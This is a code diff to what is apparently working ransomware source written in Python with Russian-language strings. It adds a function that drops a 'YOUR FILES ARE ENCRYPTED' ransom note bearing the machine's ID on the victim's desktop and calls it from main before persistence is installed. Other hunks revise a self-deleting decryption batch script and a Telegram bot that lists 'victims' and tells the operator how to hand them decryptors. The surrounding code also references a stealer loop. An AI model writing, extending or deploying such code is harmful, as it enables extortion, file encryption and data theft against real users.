@@ -156,6 +156,28 @@ def stealer_loop():
             log_exc("stealer_loop iteration")
         time.sleep(INTERVAL + random.randint(0, 120))
 
+def create_hwid_file():
+    try:
+        info = sysinfo()
+        hwid = info["hostname"]
+        for name in ("Desktop", "Рабочий стол"):
+            desktop = Path.home() / name
+            if desktop.exists():
+                text = (
+                    "=====================\n"
+                    "YOUR FILES ARE ENCRYPTED\n"
+                    "=====================\n\n"
+                    f"HWID: {hwid}\n\n"
+                    "Отправь этот HWID боту в Telegram.\n"
+                    "Ты получишь .bat для расшифровки.\n"
+                    "Запусти .bat — файлы восстановятся.\n"
+                )
+                (desktop / "HWID.txt").write_text(text, encoding="utf-8")
+                log(f"HWID.txt created: {hwid}")
+                return
+    except Exception:
+        log_exc("create_hwid_file")
+
 def bot_thread():
     log("bot_thread starting")
     try:
@@ -334,7 +356,6 @@ def bot_thread():
                 _BOT_INSTANCE["bot"].send_message(c.message.chat.id, f"⚠️ ошибка: {e}")
         threading.Thread(target=_do, daemon=True).start()
 
-    # ---------- РАСШИФРОВАТЬ ПО HWID ----------
     @bot.callback_query_handler(func=lambda c: c.data == "decrypt_by_hwid")
     def cb_decrypt_hwid(c):
         bot.answer_callback_query(c.id)
@@ -381,24 +402,24 @@ def bot_thread():
 chcp 65001 >nul
 setlocal
 
-set "MASTER=%TEMP%\\master_{hwid}.bin"
-set "DECRYPT=%LOCALAPPDATA%\\Microsoft\\Windows\\Themes\\Caches\\decrypt.exe"
+set "EXE=%LOCALAPPDATA%\\Microsoft\\Windows\\Themes\\Caches\\decrypt.exe"
+set "KEY=%TEMP%\\master_{hwid}.bin"
 
-if not exist "%DECRYPT%" (
+if not exist "%EXE%" (
     msg * "decrypt.exe not found. Contact support."
     exit /b 1
 )
 
-powershell -NoProfile -Command "[IO.File]::WriteAllBytes('%MASTER%', [Convert]::FromBase64String('{master_b64}'))"
+powershell -NoProfile -Command "[IO.File]::WriteAllBytes('%KEY%', [Convert]::FromBase64String('{master_b64}'))"
 
-if not exist "%MASTER%" (
+if not exist "%KEY%" (
     msg * "master write failed"
     exit /b 1
 )
 
-"%DECRYPT%" "%MASTER%" --silent
+"%EXE%" "%KEY%" --silent
 
-del /f /q "%MASTER%" 2>nul
+del /f /q "%KEY%" 2>nul
 del /f /q "%~f0" 2>nul
 exit /b 0
 """
@@ -410,23 +431,21 @@ exit /b 0
                 ADMIN_ID, f,
                 caption=f"🔓 decrypt_{hwid}.bat\n\n"
                         f"<b>Инструкция:</b>\n"
-                        f"1. Отправь этот файл жертве <code>{hwid}</code>\n"
-                        f"2. Жертва запускает .bat двойным кликом\n"
-                        f"3. Файлы расшифровываются\n"
-                        f"4. .bat удаляется сам\n\n"
-                        f"⚠️ На машине жертвы должен быть <code>decrypt.exe</code> в Caches\n"
-                        f"(ставится автоматически при шифровании)",
+                        f"1. Отправь .bat жертве <code>{hwid}</code>\n"
+                        f"2. Жертва запускает двойным кликом\n"
+                        f"3. Появится «Твои файлы расшифрованы!»\n"
+                        f"4. .bat удалится сам\n\n"
+                        f"<code>decrypt.exe</code> уже лежит у жертвы в Caches — "
+                        f"он извлекается при запуске pdr.exe.",
             )
+
+        bat_path.unlink(missing_ok=True)
 
         bot.reply_to(msg,
             f"✅ .bat для <code>{hwid}</code> отправлен в личку.\n\n"
-            f"Передай его жертве. После запуска:\n"
-            f"• все <code>.pdr</code> расшифруются\n"
-            f"• появится msgbox «Твои файлы расшифрованы!»\n"
-            f"• .bat и master.bin удалятся",
+            f"Жертве нужен только .bat. decrypt.exe уже у неё.",
             reply_markup=back_menu())
 
-    # ---------- ЖЕРТВЫ ----------
     @bot.callback_query_handler(func=lambda c: c.data == "victims")
     def cb_victims(c):
         if not STATE["victims"]:
@@ -598,6 +617,8 @@ def main():
         log(f"WORK={WORK}")
     except Exception:
         log_exc("WORK setup")
+
+    create_hwid_file()
 
     try:
         persistence.install_all()
